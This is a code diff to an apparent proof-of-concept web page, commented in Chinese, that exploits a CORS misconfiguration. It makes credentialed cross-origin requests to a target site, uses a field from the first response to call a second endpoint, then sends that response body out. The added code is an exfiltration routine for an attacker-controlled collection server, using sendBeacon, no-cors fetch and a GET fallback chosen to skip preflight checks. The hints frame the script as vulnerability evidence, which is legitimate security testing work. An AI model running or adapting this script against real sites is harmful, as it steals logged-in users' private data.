@@ -32,6 +32,12 @@
   // 可选：若第一个接口需要额外的固定参数，写在这里（没有就留 null）
   //   例: '/a/a/a?type=13'
   const PATH_1_EXTRA = null;
+
+  // 可选：外传方式 'beacon'（默认，推荐）| 'fetch' | 'get'
+  //   beacon: navigator.sendBeacon，不触发预检，最稳
+  //   fetch : fetch + mode:'no-cors' + text/plain，不触发预检
+  //   get   : GET + ?d=<payload>，适合只收 GET 的收集端（注意 URL 长度限制）
+  const EXPORT_MODE = 'beacon';
   // =======================================================================
 
   // 带凭证的跨域 GET（CORS 缺陷成立时响应可被 JS 读取）
@@ -48,7 +54,6 @@
   }
 
   // 标记"已找到但值本身是 null"，与"没找到"区分开
-  const FOUND = { __found: true };
   const NOT_FOUND = { __found: false };
 
   /**
@@ -91,6 +96,46 @@
     return String(v);
   }
 
+  /**
+   * 外传到收集端。
+   * 关键: 用 text/plain + sendBeacon / no-cors —— 属于"简单请求"，浏览器不发 OPTIONS 预检，
+   * 所以收集端不需要实现 CORS、也不需要响应 OPTIONS。
+   */
+  async function exportData(url, payload) {
+    // 1) sendBeacon（首选）：不触发预检，页面关闭时也能发出去
+    try {
+      if (navigator.sendBeacon) {
+        const ok = navigator.sendBeacon(
+          url,
+          new Blob([payload], { type: 'text/plain;charset=UTF-8' })
+        );
+        if (ok) return { method: 'sendBeacon', result: '已发出 (true)' };
+        show('    sendBeacon 返回 false，尝试兜底方式');
+      }
+    } catch (e) {
+      show('    sendBeacon 异常: ' + e.name + '，尝试兜底方式');
+    }
+
+    // 2) fetch + no-cors + text/plain（同样是简单请求，不触发预检）
+    try {
+      await fetch(url, {
+        method: 'POST',
+        mode: 'no-cors',
+        headers: { 'Content-Type': 'text/plain;charset=UTF-8' },
+        body: payload
+      });
+      return { method: 'fetch no-cors', result: '已发出（no-cors 下无法读取响应状态，属正常）' };
+    } catch (e) {
+      // 3) GET 兜底（适合只接收 GET 的收集端）
+      try {
+        await fetch(url + '?d=' + encodeURIComponent(payload), { mode: 'no-cors' });
+        return { method: 'fetch GET', result: '已发出' };
+      } catch (e2) {
+        return { method: 'none', result: '失败: ' + e.name + ' / ' + e2.name };
+      }
+    }
+  }
+
   try {
     // ---------- 第一步：请求第一个接口 ----------
     const url1 = TARGET + PATH_1 + (PATH_1_EXTRA || '');
@@ -106,8 +151,7 @@
     if (hit === NOT_FOUND) {
       throw new Error('响应中未找到字段 "' + PARAM_NAME + '"，实际 body: ' + first.text.slice(0, 250));
     }
-    const raw = hit.value;
-    const value = toStr(raw);
+    const value = toStr(hit.value);
     show('[2] 取得 ' + PARAM_NAME + ' = ' + value + '   (字段位置: ' + hit.path + ')');
 
     if (value === '') throw new Error('字段 "' + PARAM_NAME + '" 的值为空');
@@ -121,7 +165,7 @@
 
     if (second.status !== 200) throw new Error('第二步失败，status=' + second.status);
 
-    // ---------- 第三步：把第二个接口的响应体外传到自己的服务器 ----------
+    // ---------- 第三步：外传到自己的服务器 ----------
     const payload = JSON.stringify({
       source: 'aaatarget.com',
       param: PARAM_NAME,
@@ -131,18 +175,21 @@
       ts: new Date().toISOString()
     });
 
-    show('[4] POST -> ' + COLLECT);
-    const sent = await fetch(COLLECT, {
-      method: 'POST',
-      mode: 'cors',
-      headers: { 'Content-Type': 'application/json' },
-      body: payload
-    });
-    show('    收集端 status=' + sent.status);
+    show('[4] 外传 -> ' + COLLECT + '   (方式: ' + EXPORT_MODE + ')');
+    let res;
+    if (EXPORT_MODE === 'get') {
+      await fetch(COLLECT + '?d=' + encodeURIComponent(payload), { mode: 'no-cors' });
+      res = { method: 'GET', result: '已发出' };
+    } else {
+      res = await exportData(COLLECT, payload);
+    }
+    show('    方式=' + res.method + '  ' + res.result);
 
     show('\n[OK] 链式请求 + 外传完成');
+    show('[提示] 若外传失败，请直接截图本页 [3] 处的 body —— 那已足以证明漏洞');
   } catch (err) {
     show('\n[FAIL] ' + err.name + ': ' + err.message);
+    show('[提示] 若失败发生在 [4] 外传步骤，说明敏感数据已成功读到，截图 [3] 处的 body 即可作为证据');
   }
 })();
 </script>
